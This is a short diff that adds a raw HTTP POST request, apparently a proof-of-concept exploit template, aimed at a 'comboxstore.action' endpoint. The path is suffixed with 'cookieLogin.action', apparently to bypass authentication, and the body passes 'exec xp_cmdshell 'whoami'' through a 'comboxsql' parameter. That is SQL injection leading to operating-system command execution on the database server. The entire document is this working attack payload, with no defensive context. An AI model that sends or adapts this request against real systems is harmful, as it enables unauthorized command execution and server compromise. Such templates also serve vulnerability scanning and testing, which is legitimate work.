@@ -1,0 +1,6 @@
+POST /mainFunctions/comboxstore.action;cookieLogin.action HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 41
+
+comboxsql=exec%20xp_cmdshell%20'whoami'
